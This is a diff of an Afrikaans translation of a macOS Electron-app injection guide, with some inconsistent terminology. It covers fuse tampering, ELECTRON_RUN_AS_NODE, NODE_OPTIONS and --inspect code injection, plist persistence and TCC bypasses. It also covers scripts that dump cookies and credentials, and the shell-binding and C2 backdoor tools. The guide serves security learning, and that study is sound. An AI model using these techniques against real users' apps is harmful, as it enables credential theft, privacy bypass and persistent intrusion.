@@ -1,31 +1,31 @@
-# macOS Electron-toepassings Injection
+# <span class="translation-source-anchor" id="macos-electron-applications-injection"></span>Inspuiting in macOS Electron-toepassings
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-## Basiese inligting
+## <span class="translation-source-anchor" id="basic-information"></span>Basiese inligting
 
-As jy nie weet wat Electron is nie, kan jy [**hier baie inligting vind**](https://book.hacktricks.wiki/en/desktop-application-security/electron-desktop-apps/index.html#rce-xss--contextisolation). Maar weet vir eers net dat Electron **node** uitvoer.\
-En node het sekere **parameters** en **omgewingsveranderlikes** wat gebruik kan word om dit **ander kode te laat uitvoer**, benewens die aangeduide lêer.
+As jy nie weet wat Electron is nie, kan jy [**hier baie inligting vind**](https://book.hacktricks.wiki/en/desktop-application-security/electron-desktop-apps/index.html#rce-xss--contextisolation). Maar vir nou hoef jy net te weet dat Electron **node** laat loop.\
+En node het sekere **parameters** en **omgewingsveranderlikes** wat gebruik kan word om **ander kode te laat uitvoer** buiten die aangeduide lêer.
 
-Sien [Electron local code injection and snapshot tampering](../../../desktop-application-security/electron-desktop-apps/electron-local-code-injection-and-snapshot-tampering.md) vir die kruisplatform-voorvereiste van plaaslike skryftoegang en ASAR/V8-snapshotpaaie.
+Vir die voorvereiste van plaaslike skryftoegang wat platforms kruis, en ASAR/V8-kiekiepaadjies, sien [Electron se plaaslike kode-inspuiting en geknoei met kiekies](../../../desktop-application-security/electron-desktop-apps/electron-local-code-injection-and-snapshot-tampering.md).
 
-### Electron Fuses
+### <span class="translation-source-anchor" id="electron-fuses"></span>Electron-smeltings
 
-Hierdie tegnieke word hierna bespreek, maar onlangs het Electron verskeie **sekuriteitsvlae bygevoeg om dit te voorkom**. Dit is die [**Electron Fuses**](https://www.electronjs.org/docs/latest/tutorial/fuses), en dit is dié wat gebruik word om te **voorkom** dat Electron-toepassings op macOS **willekeurige kode laai**:<sup>[[1]](#references)</sup>
+Hierdie tegnieke word volgende bespreek, maar Electron het die afgelope tyd verskeie **sekuriteitsvlae bygevoeg om dit te voorkom**. Dit is die [**Electron-smeltings**](https://www.electronjs.org/docs/latest/tutorial/fuses), en dit is dié wat gebruik word om te **voorkom** dat Electron-toepassings op macOS **willekeurige kode laai**:<sup>[[1]](#references)</sup>
 
-- **`RunAsNode`**: Indien dit gedeaktiveer is, voorkom dit dat die omgewingsveranderlike **`ELECTRON_RUN_AS_NODE`** gebruik word om kode in te spuit.
-- **`EnableNodeCliInspectArguments`**: Indien dit gedeaktiveer is, word parameters soos `--inspect` en `--inspect-brk` nie in ag geneem nie. Dit voorkom dat kode op hierdie manier ingespuit word.
-- **`EnableEmbeddedAsarIntegrityValidation`**: Indien dit geaktiveer is, word die gelaaide **`asar`**-**lêer** deur macOS **gevalideer**. Dit **voorkom** dus **kode-inspuiting** deur die inhoud van hierdie lêer te wysig.
-- **`OnlyLoadAppFromAsar`**: Indien dit geaktiveer is, sal daar nie in die volgende volgorde gesoek word om te laai nie: **`app.asar`**, **`app`** en laastens **`default_app.asar`**. Dit sal slegs `app.asar` nagaan en gebruik, wat verseker dat dit, **wanneer dit gekombineer** word met die **`embeddedAsarIntegrityValidation`**-fuse, **onmoontlik** is om **ongevalideerde kode te laai**.
-- **`LoadBrowserProcessSpecificV8Snapshot`**: Indien dit geaktiveer is, gebruik die blaaierproses die lêer genaamd `browser_v8_context_snapshot.bin` vir sy V8-snapshot.
+- **`RunAsNode`**: As dit gedeaktiveer is, voorkom dit dat die omgewingsveranderlike **`ELECTRON_RUN_AS_NODE`** gebruik word om kode in te spuit.
+- **`EnableNodeCliInspectArguments`**: As dit gedeaktiveer is, sal parameters soos `--inspect` en `--inspect-brk` nie toegepas word nie. Dit verhoed hierdie manier om kode in te spuit.
+- **`EnableEmbeddedAsarIntegrityValidation`**: As dit geaktiveer is, sal die gelaaide **`asar`** -**lêer** deur macOS **gevalideer** word. Dit **voorkom** dus **kode-inspuiting** deur die inhoud van hierdie lêer te wysig.
+- **`OnlyLoadAppFromAsar`**: As dit geaktiveer is, sal daar, in plaas daarvan om in die volgende volgorde te soek om te laai: **`app.asar`**, **`app`** en laastens **`default_app.asar`**. Dit sal slegs app.asar nagaan en gebruik, en verseker dus dat dit, wanneer dit met die **`embeddedAsarIntegrityValidation`** -smelting **gekombineer** word, **onmoontlik** is om **ongevalideerde kode te laai**.
+- **`LoadBrowserProcessSpecificV8Snapshot`**: As dit geaktiveer is, gebruik die blaaierproses die lêer genaamd `browser_v8_context_snapshot.bin` vir sy V8-kiekie.
 
-Nog ’n interessante fuse wat nie kode-inspuiting sal voorkom nie, is:
+Nog ’n interessante smelting wat nie kode-inspuiting sal voorkom nie, is:
 
-- **EnableCookieEncryption**: Indien dit geaktiveer is, word die koekiestoor op skyf met kriptografiese sleutels op bedryfstelselvlak geënkripteer.
+- **EnableCookieEncryption**: As dit geaktiveer is, word die koekiewinkel op skyf geënkripteer met behulp van kriptografiese sleutels op bedryfstelselvlak.
 
-### Kontroleer Electron Fuses
+### <span class="translation-source-anchor" id="checking-electron-fuses"></span>Kontroleer van Electron-smeltings
 
-Jy kan hierdie **vlae** vanaf ’n toepassing **nagaan** met:
+Jy kan **hierdie vlae** van ’n toepassing af nagaan met:
 
 ```bash
 npx @electron/fuses read --app /Applications/Slack.app
@@ -41,36 +41,36 @@ Fuse Version: v1
   LoadBrowserProcessSpecificV8Snapshot is Disabled
 ```
 
-### Modifying Electron Fuses
+### <span class="translation-source-anchor" id="modifying-electron-fuses"></span>Wysig van Electron-smeltings
 
-Soos die [**dokumentasie noem**](https://www.electronjs.org/docs/latest/tutorial/fuses#runasnode), word die **Electron Fuses**-konfigurasie binne die **Electron binary** ingestel, wat êrens die string **`dL7pKGdnNz796PbbjQWNKmHXBZaB9tsX`** bevat.<sup>[[1]](#references)</sup>
+Soos die [**dokumentasie noem**](https://www.electronjs.org/docs/latest/tutorial/fuses#runasnode), word die konfigurasie van die **Electron-smeltings** binne die **Electron-binêre lêer** gestoor, wat êrens die string **`dL7pKGdnNz796PbbjQWNKmHXBZaB9tsX`** bevat.<sup>[[1]](#references)</sup>
 
-In macOS-toepassings is dit tipies in `application.app/Contents/Frameworks/Electron Framework.framework/Electron Framework`
+In macOS-toepassings is dit gewoonlik by `application.app/Contents/Frameworks/Electron Framework.framework/Electron Framework`
 
 ```bash
 grep -R "dL7pKGdnNz796PbbjQWNKmHXBZaB9tsX" Slack.app/
 Binary file Slack.app//Contents/Frameworks/Electron Framework.framework/Versions/A/Electron Framework matches
 ```
 
-Jy kan hierdie lêer in [https://hexed.it/](https://hexed.it/) laai en na die vorige string soek. Ná hierdie string kan jy in ASCII die syfer "0" of "1" sien, wat aandui of elke fuse gedeaktiveer of geaktiveer is. Verander net die heksadesimale kode (`0x30` is `0` en `0x31` is `1`) om **die fuse-waardes te verander**.
+Jy kan hierdie lêer in [https://hexed.it/](https://hexed.it/) laai en na die vorige string soek. Ná hierdie string kan jy in ASCII ’n getal "0" of "1" sien wat aandui of elke lont gedeaktiveer of geaktiveer is. Verander net die heksadesimale kode (`0x30` is `0` en `0x31` is `1`) om **die lontwaardes te verander**.
 
 <figure><img src="../../../images/image (34).png" alt=""><figcaption></figcaption></figure>
 
-Let daarop dat die app nie sal loop as jy probeer om die **`Electron Framework`-binary** binne 'n app met hierdie gewysigde bytes te **oorskryf** nie.
+Let daarop dat as jy probeer om die **`Electron Framework`-binêre lêer** binne ’n toepassing te **oorheers** met hierdie grepe gewysig, sal die toepassing nie loop nie.
 
-## RCE deur kode by Electron Applications te voeg
+## <span class="translation-source-anchor" id="rce-adding-code-to-electron-applications"></span>RCE deur kode by Electron-toepassings te voeg
 
-Daar kan **eksterne JS/HTML-lêers** wees wat 'n Electron App gebruik. 'n Aanvaller kan dus kode in hierdie lêers inspuit, waarvan die handtekening nie nagegaan sal word nie, en arbitrêre kode in die konteks van die app uitvoer.
+Daar kan **eksterne JS/HTML-lêers** wees wat ’n Electron-toepassing gebruik, en ’n aanvaller kan dus kode in hierdie lêers inspuit, waarvan die handtekening nie nagegaan sal word nie, en arbitrêre kode in die konteks van die toepassing uitvoer.
 
 > [!CAUTION]
 > Daar is egter tans 2 beperkings:
 >
-> - Die **`kTCCServiceSystemPolicyAppBundles`**-toestemming is **nodig** om 'n App te wysig, so dit is by verstek nie meer moontlik nie.
-> - Die saamgestelde **`asap`**-lêer het gewoonlik die fuses **`embeddedAsarIntegrityValidation`** `and` **`onlyLoadAppFromAsar`** **geaktiveer**
+> - Die **`kTCCServiceSystemPolicyAppBundles`** -toestemming is **nodig** om ’n toepassing te wysig, dus is dit by verstek nie meer moontlik nie.
+> - Die saamgestelde **`asap`** -lêer het gewoonlik die lonte **`embeddedAsarIntegrityValidation`** `and` **`onlyLoadAppFromAsar`** `enabled`
 >
 > Dit maak hierdie aanvalspad ingewikkelder (of onmoontlik).
 
-Let daarop dat dit moontlik is om die vereiste van **`kTCCServiceSystemPolicyAppBundles`** te omseil deur die toepassing na 'n ander gids (soos **`/tmp`**) te kopieer, die vouer **`app.app/Contents`** na **`app.app/NotCon`** te hernoem, die **asar**-lêer met jou **kwaadwillige** kode te **wysig**, dit na **`app.app/Contents`** terug te hernoem en dit uit te voer.<sup>[[5]](#references)</sup>
+Let daarop dat dit moontlik is om die vereiste van **`kTCCServiceSystemPolicyAppBundles`** te omseil deur die toepassing na ’n ander gids (soos **`/tmp`**) te kopieer, die gids **`app.app/Contents`** na **`app.app/NotCon`** te hernoem, die **asar** -lêer met jou **kwaadwillige** kode te **wysig** , dit terug na **`app.app/Contents`** te hernoem en dit uit te voer.<sup>[[5]](#references)</sup>
 
 Jy kan die kode uit die asar-lêer uitpak met:
 
@@ -78,15 +78,15 @@ Jy kan die kode uit die asar-lêer uitpak met:
 npx asar extract app.asar app-decomp
 ```
 
-En pak dit weer in nadat jy dit gewysig het met:
+En dit weer verpak nadat jy dit gewysig het met:
 
 ```bash
 npx asar pack app-decomp app-new.asar
 ```
 
-## RCE met ELECTRON_RUN_AS_NODE
+## <span class="translation-source-anchor" id="rce-with-electron_run_as_node"></span>RCE met ELECTRON_RUN_AS_NODE
 
-Volgens [**die dokumentasie**](https://www.electronjs.org/docs/latest/api/environment-variables#electron_run_as_node), as hierdie omgewingsveranderlike gestel is, sal dit die proses as ’n normale Node.js-proses begin.<sup>[[6]](#references)</sup>
+Volgens [**die dokumentasie**](https://www.electronjs.org/docs/latest/api/environment-variables#electron_run_as_node), as hierdie omgewingsveranderlike gestel is, sal die proses as ’n gewone Node.js-proses begin.<sup>[[6]](#references)</sup>
 
 ```bash
 # Run this
@@ -96,11 +96,11 @@ require('child_process').execSync('/System/Applications/Calculator.app/Contents/
 ```
 
 > [!CAUTION]
-> As die fuse **`RunAsNode`** gedeaktiveer is, sal die omgewingsveranderlike **`ELECTRON_RUN_AS_NODE`** geïgnoreer word, en dit sal nie werk nie.
+> As die lont **`RunAsNode`** gedeaktiveer is, sal die omgewingsveranderlike **`ELECTRON_RUN_AS_NODE`** geïgnoreer word, en dit sal nie werk nie.
 
-### Injection vanaf die App Plist
+### <span class="translation-source-anchor" id="injection-from-the-app-plist"></span>Inspuiting vanuit die toepassing se plist
 
-Soos [**hier voorgestel**](https://www.trustedsec.com/blog/macos-injection-via-third-party-frameworks/), kan jy hierdie omgewingsveranderlike in 'n plist misbruik om persistence te handhaaf:<sup>[[2]](#references)</sup>
+Soos [**hier voorgestel**](https://www.trustedsec.com/blog/macos-injection-via-third-party-frameworks/), kan jy hierdie omgewingsveranderlike in ’n plist misbruik om volharding te handhaaf:<sup>[[2]](#references)</sup>
 
 ```xml
 <?xml version="1.0" encoding="UTF-8"?>
@@ -126,9 +126,9 @@ Soos [**hier voorgestel**](https://www.trustedsec.com/blog/macos-injection-via-t
 </plist>
 ```
 
-## RCE with `NODE_OPTIONS`
+## <span class="translation-source-anchor" id="rce-with-node_options"></span>RCE met `NODE_OPTIONS`
 
-Jy kan die payload in ’n ander lêer stoor en dit uitvoer:
+Jy kan die loonvrag in ’n ander lêer stoor en dit uitvoer:
 
 ```bash
 # Content of /tmp/payload.js
@@ -139,13 +139,13 @@ NODE_OPTIONS="--require /tmp/payload.js" ELECTRON_RUN_AS_NODE=1 /Applications/Di
 ```
 
 > [!CAUTION]
-> As die fuse **`EnableNodeOptionsEnvironmentVariable`** **gedeaktiveer** is, sal die app die env var **NODE_OPTIONS** ignoreer wanneer dit geloods word, tensy die env variable **`ELECTRON_RUN_AS_NODE`** gestel is. Dit sal ook geïgnoreer word as die fuse **`RunAsNode`** gedeaktiveer is.
+> As die lont **`EnableNodeOptionsEnvironmentVariable`** **gedeaktiveer** is, sal die toepassing die omgewingsveranderlike **NODE_OPTIONS** **ignoreer** wanneer dit begin word, tensy die omgewingsveranderlike **`ELECTRON_RUN_AS_NODE`** gestel is, wat ook **geïgnoreer** sal word as die lont **`RunAsNode`** gedeaktiveer is.
 >
 > As jy nie **`ELECTRON_RUN_AS_NODE`** stel nie, sal jy die **fout** kry: `Most NODE_OPTIONs are not supported in packaged apps. See documentation for more details.`
 
-### Injection vanuit die App Plist
+### <span class="translation-source-anchor" id="injection-from-the-app-plist-1"></span>Inspuiting vanaf die toepassing se Plist
 
-Jy kan hierdie env variable in ’n plist misbruik om persistence te behou deur hierdie sleutels by te voeg:
+Jy kan hierdie omgewingsveranderlike in ’n plist misbruik om volharding te handhaaf deur hierdie sleutels by te voeg:
 
 ```xml
 <dict>
@@ -163,9 +163,9 @@ Jy kan hierdie env variable in ’n plist misbruik om persistence te behou deur 
 </dict>
 ```
 
-## RCE met inspecting
+## <span class="translation-source-anchor" id="rce-with-inspecting"></span>RCE deur inspeksie
 
-Volgens [**hierdie**](https://medium.com/@metnew/why-electron-apps-cant-store-your-secrets-confidentially-inspect-option-a49950d6d51f), as jy ’n Electron-toepassing uitvoer met vlae soos **`--inspect`**, **`--inspect-brk`** en **`--remote-debugging-port`**, sal ’n **debug-poort oop wees** sodat jy daaraan kan koppel (byvoorbeeld vanaf Chrome by `chrome://inspect`) en **kode daarin kan inject** of selfs nuwe prosesse kan begin.<sup>[[7]](#references)</sup>\
+Volgens [**hierdie**](https://medium.com/@metnew/why-electron-apps-cant-store-your-secrets-confidentially-inspect-option-a49950d6d51f), as jy ’n Electron-toepassing uitvoer met vlae soos **`--inspect`**, **`--inspect-brk`** en **`--remote-debugging-port`**, sal ’n **ontfoutingspoort oop wees** sodat jy daaraan kan koppel (byvoorbeeld vanaf Chrome by `chrome://inspect`) en jy sal **kode daarin kan inspuit** of selfs nuwe prosesse kan begin.<sup>[[7]](#references)</sup>\
 Byvoorbeeld:
 
 ```bash
@@ -174,12 +174,12 @@ Byvoorbeeld:
 require('child_process').execSync('/System/Applications/Calculator.app/Contents/MacOS/Calculator')
 ```
 
-In [**hierdie blogplasing**](https://hackerone.com/reports/1274695) word hierdie debugging misbruik om ’n headless Chrome te laat **willekeurige lêers op willekeurige plekke aflaai**.<sup>[[8]](#references)</sup>
+In [**hierdie blogplasing**](https://hackerone.com/reports/1274695) word hierdie ontfouting misbruik om ’n koplose Chrome **willekeurige lêers na willekeurige liggings te laat aflaai**.<sup>[[8]](#references)</sup>
 
 > [!TIP]
-> As ’n app sy eie manier het om te kontroleer of env variables of params soos `--inspect` gestel is, kan jy probeer om dit tydens runtime te **omseil** met die arg `--inspect-brk`, wat **die uitvoering** aan die begin van die app sal **stop** en ’n omseiling uitvoer (byvoorbeeld deur die args of env variables van die huidige proses te oorskryf).
+> As ’n toepassing sy eie manier het om te kontroleer of omgewingsveranderlikes of parameters soos `--inspect` gestel is, kan jy probeer om dit tydens looptyd te **omseil** deur die argument `--inspect-brk` te gebruik, wat die toepassing se uitvoering aan die begin sal **stop** en ’n omseiling uitvoer (byvoorbeeld deur die huidige proses se argumente of omgewingsveranderlikes te oorskryf).
 
-Die volgende was ’n exploit: deur die app met die param `--inspect-brk` te monitor en uit te voer, was dit moontlik om die pasgemaakte beskerming te omseil (deur die params van die proses te oorskryf om `--inspect-brk` te verwyder) en daarna ’n JS-payload in te spuit om cookies en credentials uit die app te dump:
+Die volgende was ’n uitbuiting waardeur dit moontlik was om die toepassing met die parameter `--inspect-brk` te monitor en uit te voer, die pasgemaakte beskerming daarvan te omseil (deur die proses se parameters te oorskryf om `--inspect-brk` te verwyder) en daarna ’n JS-loonvrag in te spuit om koekies en aanmeldbewyse uit die toepassing te onttrek:
 
 ```python
 import asyncio
@@ -385,13 +385,13 @@ if __name__ == "__main__":
 ```
 
 > [!CAUTION]
-> As die fuse **`EnableNodeCliInspectArguments`** gedeaktiveer is, sal die app **node-parameters ignoreer** (soos `--inspect`) wanneer dit geloods word, tensy die omgewingsveranderlike **`ELECTRON_RUN_AS_NODE`** ingestel is. Dit sal ook **geïgnoreer** word as die fuse **`RunAsNode`** gedeaktiveer is.
+> As die lont **`EnableNodeCliInspectArguments`** gedeaktiveer is, sal die toepassing **Node-parameters ignoreer** (soos `--inspect`) wanneer dit begin word, tensy die omgewingsveranderlike **`ELECTRON_RUN_AS_NODE`** gestel is, wat ook **geïgnoreer** sal word as die lont **`RunAsNode`** gedeaktiveer is.
 >
-> Jy kan egter steeds die **Electron-parameter `--remote-debugging-port=9229`** gebruik, maar die vorige payload sal nie werk om ander prosesse uit te voer nie.
+> Jy kan egter steeds die **Electron-parameter `--remote-debugging-port=9229`** gebruik, maar die vorige loonvrag sal nie werk om ander prosesse uit te voer nie.
 
-Deur die parameter **`--remote-debugging-port=9222`** te gebruik, is dit moontlik om inligting uit die Electron-app te steel, soos die **geskiedenis** (met GET-opdragte) of die browser se **cookies** (hulle word **gedekripteer** binne die browser, en daar is ’n **JSON-endpoint** wat dit teruggee).
+Met die parameter **`--remote-debugging-port=9222`** is dit moontlik om inligting uit die Electron-toepassing te steel, soos die **geskiedenis** (met GET-opdragte) of die blaaier se **koekies** (aangesien hulle binne die blaaier **gedekripteer** word en daar ’n **JSON-eindpunt** is wat dit sal verskaf).
 
-Jy kan leer hoe om dit te doen [**hier**](https://posts.specterops.io/hands-in-the-cookie-jar-dumping-cookies-with-chromiums-remote-debugger-port-34c4f468844e) en [**hier**](https://slyd0g.medium.com/debugging-cookie-dumping-failures-with-chromiums-remote-debugger-8a4c4d19429f), en die outomatiese tool [WhiteChocolateMacademiaNut](https://github.com/slyd0g/WhiteChocolateMacademiaNut) of ’n eenvoudige script soos hierdie gebruik:<sup>[[9]](#references)[[10]](#references)</sup>
+Jy kan [**hier**](https://posts.specterops.io/hands-in-the-cookie-jar-dumping-cookies-with-chromiums-remote-debugger-port-34c4f468844e) leer hoe om dit te doen, en [**hier**](https://slyd0g.medium.com/debugging-cookie-dumping-failures-with-chromiums-remote-debugger-8a4c4d19429f), en gebruik die outomatiese hulpmiddel [WhiteChocolateMacademiaNut](https://github.com/slyd0g/WhiteChocolateMacademiaNut) of ’n eenvoudige skrip soos:<sup>[[9]](#references)[[10]](#references)</sup>
 
 ```python
 import websocket
@@ -403,9 +403,9 @@ print(ws.recv()
 
 
 
-### Injection vanaf die App Plist
+### <span class="translation-source-anchor" id="injection-from-the-app-plist-2"></span>Inspuiting vanaf die toepassing se Plist
 
-Jy kan hierdie omgewingsveranderlike in ’n plist misbruik om persistensie te behou deur hierdie sleutels by te voeg:
+Jy kan hierdie omgewingsveranderlike in ’n plist misbruik om volharding te handhaaf deur hierdie sleutels by te voeg:
 
 ```xml
 <dict>
@@ -421,42 +421,42 @@ Jy kan hierdie omgewingsveranderlike in ’n plist misbruik om persistensie te b
 </dict>
 ```
 
-## TCC-omseiling deur ouer weergawes te misbruik
+## <span class="translation-source-anchor" id="tcc-bypass-abusing-older-versions"></span>TCC-omseiling deur ouer weergawes te misbruik
 
 > [!TIP]
-> Die TCC-daemon van macOS kontroleer nie die uitgevoerde weergawe van die toepassing nie. As jy dus **nie met enige van die vorige tegnieke kode in ’n Electron-toepassing kan inject nie**, kan jy ’n vorige weergawe van die APP aflaai en kode daarin inject, aangesien dit steeds die TCC-privileges sal hê (tensy Trust Cache dit voorkom).
+> Die TCC-daemon van macOS kontroleer nie die uitgevoerde weergawe van die toepassing nie. Dus, as jy **nie kode in ’n Electron-toepassing kan inspuit nie** met enige van die vorige tegnieke, kan jy ’n vorige weergawe van die TOEPASSING aflaai en kode daarin inspuit, aangesien dit steeds die TCC-voorregte sal kry (tensy Trust Cache dit verhoed).
 
-## Voer nie-JS-kode uit
+## <span class="translation-source-anchor" id="run-non-js-code"></span>Voer nie-JS-kode uit
 
-Met die vorige tegnieke kan jy **JS-kode binne die proses van die Electron-toepassing uitvoer**. Onthou egter dat die **child processes onder dieselfde sandbox-profiel as die ouertoepassing loop en hul TCC-permissies erf**.\
-As jy dus entitlements wil misbruik om byvoorbeeld toegang tot die kamera of mikrofoon te kry, kan jy eenvoudig **’n ander binary vanuit die proses uitvoer**.
+Die vorige tegnieke sal jou in staat stel om **JS-kode binne die proses van die Electron-toepassing uit te voer**. Onthou egter dat die **kindprosesse onder dieselfde sandbox-profiel as** die ouertoepassing loop en **hul TCC-toestemmings erf**.\
+As jy dus byvoorbeeld toestemmings wil misbruik om toegang tot die kamera of mikrofoon te kry, kan jy eenvoudig **’n ander binêre lêer vanuit die proses laat loop**.
 
-## Noemenswaardige Electron macOS-kwesbaarhede (2023-2024)
+## <span class="translation-source-anchor" id="notable-electron-macos-vulnerabilities-2023-2024"></span>Noemenswaardige Electron-kwesbaarhede in macOS (2023–2024)
 
-### CVE-2023-44402 – ASAR-integriteitsomseiling
+### <span class="translation-source-anchor" id="cve-2023-44402--asar-integrity-bypass"></span>CVE-2023-44402 – Omseiling van ASAR-integriteitskontroles
 
-Electron ≤22.3.23 en verskeie 23-27-voorvrystellings het ’n aanvaller met skryftoegang tot die `.app/Contents/Resources`-lêergids toegelaat om die `embeddedAsarIntegrityValidation` **en** `onlyLoadAppFromAsar`-fuses te omseil. Die fout was ’n *lêertipeverwarring* in die integriteitskontroleerder wat toegelaat het dat ’n vervaardigde **lêergids genaamd `app.asar`** in plaas van die gevalideerde argief gelaai word. Gevolglik is enige JavaScript in daardie lêergids uitgevoer wanneer die toepassing begin het. Selfs verskaffers wat die hardening-riglyne gevolg en albei fuses geaktiveer het, was dus steeds kwesbaar op macOS.<sup>[[3]](#references)</sup>
+Electron ≤22.3.23 en verskeie voorvrystellings van 23–27 het ’n aanvaller met skryftoegang tot die `.app/Contents/Resources`-lêergids toegelaat om die `embeddedAsarIntegrityValidation` **en** `onlyLoadAppFromAsar`-smeltstukke te omseil. Die fout was ’n *verwarring oor lêertipes* in die integriteitskontroleerder, wat veroorsaak het dat ’n vervaardigde **lêergids met die naam `app.asar`** gelaai is in plaas van die gevalideerde argief. Gevolglik is enige JavaScript wat in daardie lêergids geplaas is, uitgevoer wanneer die toepassing begin het. Selfs verskaffers wat die verhardingsriglyne gevolg en albei smeltstukke geaktiveer het, was dus steeds kwesbaar op macOS.<sup>[[3]](#references)</sup>
 
-Reggestelde Electron-weergawes: **22.3.24**, **24.8.3**, **25.8.1**, **26.2.1** en **27.0.0-alpha.7**. Aanvallers wat ’n toepassing vind wat ’n ouer build gebruik, kan `Contents/Resources/app.asar` met hul eie lêergids oorskryf om kode met die toepassing se TCC-entitlements uit te voer.<sup>[[3]](#references)</sup> 
+Reggemaakte Electron-weergawes: **22.3.24**, **24.8.3**, **25.8.1**, **26.2.1** en **27.0.0-alpha.7**. Aanvallers wat ’n toepassing vind wat ’n ouer weergawe gebruik, kan `Contents/Resources/app.asar` met hul eie lêergids vervang om kode met die toepassing se TCC-toestemmings uit te voer.<sup>[[3]](#references)</sup> 
 
-### 2024-“RunAsNode” / “enableNodeCliInspectArguments”-CVE-groepering
+### <span class="translation-source-anchor" id="2024-runasnode--enablenodecliinspectarguments-cve-cluster"></span>CVE-groep van 2024: “RunAsNode” / “enableNodeCliInspectArguments”
 
-In Januarie 2024 het ’n reeks CVE’s (CVE-2024-23738 tot CVE-2024-23743) aan die lig gebring dat baie Electron-toepassings met die **RunAsNode**- en **EnableNodeCliInspectArguments**-fuses steeds geaktiveer word. ’n Plaaslike aanvaller kan die program dus herbegin met die omgewingsveranderlike `ELECTRON_RUN_AS_NODE=1` of vlae soos `--inspect-brk` om dit in ’n *generiese* Node.js-proses te verander en al die toepassing se sandbox- en TCC-permissies te erf.<sup>[[4]](#references)</sup>
+In Januarie 2024 het ’n reeks CVE’s (CVE-2024-23738 tot CVE-2024-23743) aan die lig gebring dat baie Electron-toepassings met die **RunAsNode** - en **EnableNodeCliInspectArguments** -smeltstukke steeds geaktiveer verskeep word. ’n Plaaslike aanvaller kan die program dus herbegin met die omgewingsveranderlike `ELECTRON_RUN_AS_NODE=1` of vlae soos `--inspect-brk` om dit in ’n *generiese* Node.js-proses te verander en al die toepassing se sandbox- en TCC-toestemmings te erf.<sup>[[4]](#references)</sup>
 
-Hoewel die Electron-span die “kritieke” gradering betwis het en opgemerk het dat ’n aanvaller reeds plaaslike kode-uitvoering nodig het, is die kwessie steeds waardevol tydens post-exploitation omdat dit enige kwesbare Electron-bundel omskep in ’n *living-off-the-land*-binary wat byvoorbeeld Contacts, Photos of ander sensitiewe hulpbronne kan lees waartoe die rekenaartoepassing voorheen toegang gekry het.<sup>[[4]](#references)</sup>
+Hoewel die Electron-span die “kritieke” gradering betwis het en daarop gewys het dat ’n aanvaller reeds kode plaaslik moet kan uitvoer, is die kwessie steeds nuttig ná uitbuiting, omdat dit enige kwesbare Electron-bundel omskep in ’n *living-off-the-land* -binêre lêer wat byvoorbeeld Kontakte, Foto’s of ander sensitiewe hulpbronne kan lees waartoe die rekenaartoepassing voorheen toegang verleen is.<sup>[[4]](#references)</sup>
 
 Verdedigingsriglyne van die Electron-onderhouers:<sup>[[4]](#references)</sup>
 
-* Deaktiveer die `RunAsNode`- en `EnableNodeCliInspectArguments`-fuses in production-builds.
-* Gebruik die nuwer **UtilityProcess**-API as jou toepassing wettiglik ’n helper-Node.js-proses benodig, eerder as om daardie fuses weer te aktiveer. 
+* Deaktiveer die `RunAsNode`- en `EnableNodeCliInspectArguments`-smeltstukke in produksiebouwe.
+* Gebruik die nuwer **UtilityProcess** -API as jou toepassing wettiglik ’n helper-Node.js-proses benodig, eerder as om daardie smeltstukke weer te aktiveer. 
 
-## Outomatiese injection
+## <span class="translation-source-anchor" id="automatic-injection"></span>Outomatiese inspuiting
 
 - [**electroniz3r**](https://github.com/r3ggi/electroniz3r)
 
-Die instrument [**electroniz3r**](https://github.com/r3ggi/electroniz3r) kan maklik gebruik word om **kwesbare Electron-toepassings** te vind wat geïnstalleer is, en kode daarin te inject. Hierdie instrument sal probeer om die **`--inspect`**-tegniek te gebruik:<sup>[[5]](#references)</sup>
+Die nutsding [**electroniz3r**](https://github.com/r3ggi/electroniz3r) kan maklik gebruik word om geïnstalleerde **kwesbare Electron-toepassings te vind** en kode daarin in te spuit. Hierdie nutsding sal probeer om die **`--inspect`** -tegniek te gebruik:<sup>[[5]](#references)</sup>
 
-Jy moet dit self compileer en kan dit soos volg gebruik:
+Jy moet dit self saamstel en kan dit soos volg gebruik:
 
 ```bash
 # Find electron apps
@@ -496,19 +496,19 @@ Shell binding requested. Check `nc 127.0.0.1 12345`
 
 - [https://github.com/boku7/Loki](https://github.com/boku7/Loki)
 
-Loki is ontwerp om Electron-toepassings te backdoor deur die toepassings se JavaScript-lêers met Loki se Command & Control JavaScript-lêers te vervang.
+Loki is ontwerp om Electron-toepassings te plaasdeurkraak deur die toepassings se JavaScript-lêers met Loki se Command & Control-JavaScript-lêers te vervang.
 
 ## <span class="translation-source-anchor" id="references"></span>Verwysings
 
-- [1] [Electron Fuses](https://www.electronjs.org/docs/latest/tutorial/fuses)
-- [2] [macOS-inspuiting via derdeparty-raamwerke - TrustedSec](https://www.trustedsec.com/blog/macos-injection-via-third-party-frameworks)
+- [1] [Electron-sekerings](https://www.electronjs.org/docs/latest/tutorial/fuses)
+- [2] [macOS-inspuiting via derdepartyraamwerke - TrustedSec](https://www.trustedsec.com/blog/macos-injection-via-third-party-frameworks)
 - [3] [ASAR-integriteitsomseiling via lêertipeverwarring (GHSA-7m48-wc93-9g85)](https://github.com/electron/electron/security/advisories/GHSA-7m48-wc93-9g85)
 - [4] [Verklaring oor 'runAsNode'-CVE's - Electron](https://www.electronjs.org/blog/statement-run-as-node-cves)
-- [5] [DEF CON 31 - macOS-privaatheid ELECTRONiseer - ’n Nuwe wapen in jou Red Teaming-wapenrusting - Wojciech Reguła](https://m.youtube.com/watch?v=VWQY5R2A6X8)
+- [5] [DEF CON 31 - ELECTRONisering van macOS-privaatheid - 'n nuwe wapen in jou Red Teaming-wapenrusting - Wojciech Reguła](https://m.youtube.com/watch?v=VWQY5R2A6X8)
 - [6] [Omgewingsveranderlikes | Electron](https://www.electronjs.org/docs/latest/api/environment-variables#electron_run_as_node)
-- [7] [Waarom Electron-toepassings nie jou geheime vertroulik kan stoor nie: --inspect-opsie](https://medium.com/@metnew/why-electron-apps-cant-store-your-secrets-confidentially-inspect-option-a49950d6d51f)
-- [8] [HackerOne-verslag #1274695 - Electron-ontfouting misbruik om arbitrêre lêers af te laai](https://hackerone.com/reports/1274695)
-- [9] [Hande in die koekiepot: Koekies aflaai met Chromium se Remote Debugger-poort - SpecterOps](https://posts.specterops.io/hands-in-the-cookie-jar-dumping-cookies-with-chromiums-remote-debugger-port-34c4f468844e)
-- [10] [Ontfouting van foute met die aflaai van koekies met Chromium se Remote Debugger - slyd0g](https://slyd0g.medium.com/debugging-cookie-dumping-failures-with-chromiums-remote-debugger-8a4c4d19429f)
